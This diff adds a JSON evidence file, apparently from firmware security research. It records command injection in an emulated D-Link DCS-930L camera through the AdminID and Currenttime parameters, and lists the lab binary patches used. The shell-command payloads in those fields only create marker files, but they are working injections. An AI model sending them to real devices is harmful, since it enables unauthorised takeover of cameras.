@@ -1,0 +1,59 @@
+{
+  "schema": "mango-dcs930l-dynamic-evidence/1",
+  "rootfs": "/home/vboxuser/dcs930l-rootfs",
+  "tests": [
+    {
+      "name": "setSystemAdmin_AdminID",
+      "request": {
+        "method": "POST",
+        "path": "/setSystemAdmin",
+        "fields": {
+          "AdminID": "';:>/tmp/b;#",
+          "ConfigSystemAdmin": "Apply",
+          "ReplySuccessPage": "advanced.htm",
+          "ReplyErrorPage": "errradv.htm"
+        }
+      },
+      "http_status": 200,
+      "marker_path": "/tmp/b",
+      "marker_exists": true,
+      "cgi_system": "CameraName=\r\nLocation=\r\nAdminID=&apos;;:&gt;/tmp/b;#\r\nAdminPassword=\r\nLEDControl=0\r\nSnapshotURLAuthentication=0",
+      "log_tail": "write 'random state'\nwriting new private key to 'serverkey.pem'\n-----\nCould not open mtd device\ntotal files=70\ntotal file types=3\next=js      , num=3\next=css     , num=1\next=htm     , num=66\nalphapd: Can't get lan ip from sysinfo!\nalphapd: Running at address 127.0.0.1:80\nCould not open mtd device\nsed: unmatched '/'\ncp: cannot stat '/etc/newpw': No such file or directory\nCould not open mtd device\nCould not open mtd device\nCould not open mtd device\nCould not open mtd device\nchpasswd: no user name\n"
+    },
+    {
+      "name": "Currenttime_ip_only_baseline",
+      "request": {
+        "method": "GET",
+        "path": "/?Currenttime=x%3Btouch%24%7BIFS%7D%2Ftmp%2Fc"
+      },
+      "http_status": 200,
+      "marker_path": "/tmp/c",
+      "marker_exists": false
+    },
+    {
+      "name": "Currenttime_time_gate_bypassed",
+      "request": {
+        "method": "GET",
+        "path": "/?Currenttime=x%3Btouch%24%7BIFS%7D%2Ftmp%2Fc"
+      },
+      "http_status": 200,
+      "marker_path": "/tmp/c",
+      "marker_exists": true,
+      "log_tail": "...................................................++++++\nunable to write 'random state'\ne is 65537 (0x10001)\nGenerating a 1024 bit RSA private key\n...............................++++++\n..++++++\nunable to write 'random state'\nwriting new private key to 'serverkey.pem'\n-----\nCould not open mtd device\ntotal files=70\ntotal file types=3\next=js      , num=3\next=css     , num=1\next=htm     , num=66\nalphapd: Can't get lan ip from sysinfo!\nalphapd: Running at address 127.0.0.1:80\ndate: invalid date 'x'\n"
+    }
+  ],
+  "hashes": {
+    "firmware": "8a6c71c0d4c99ec7ed40c73fe21cb269c37d8f69df4aba5b85bb66fff3f85eef",
+    "rootfs_cpio": "6a9f244887d5b04c9f5b7b81d98ca4b7a97cbfa3e49f5cc59ddbde598931f785",
+    "alphapd_orig": "ba2e47c6a9c4e44d4f6a45d31e85839e979e20ebf3ea1d786005a30ae3ecdcf4",
+    "nvram_daemon_orig": "794f5d2918c5f4bec44ba553638ac327b691f58267542848c07af7544ba92ee0",
+    "alphapd_lab_ip": "a756006f518a2f144cc7dc826df1ee0907b8d0ac73650b48164981cf46cfd408",
+    "alphapd_lab_ip_time": "1852b99534897e14a7b72bfee0c20aa28a9b3c76271827132eb15a3da13bc908"
+  },
+  "lab_patches": {
+    "nvram_daemon": "NOP six initialization-failure branches (file offsets 0x4b20,0x4b3c,0x4b58,0x4b74,0x4b90,0x4bac) so daemon stays alive without MTD/GPIO",
+    "alphapd_ip": "replace nvram IP lookup at file offsets 0x8e60/0x8e68 with constant 0x46c938 (127.0.0.1)",
+    "alphapd_time_gate": "NOP branches at file offsets 0x138f4/0x138fc to force websKernalParameter time comparison path for Currenttime test"
+  },
+  "auth_note": "Lab nvram defaults had empty AdminID/AdminPassword during the AdminID request, so alphapd returned no authentication challenge; stock authentication state is not verified."
+}
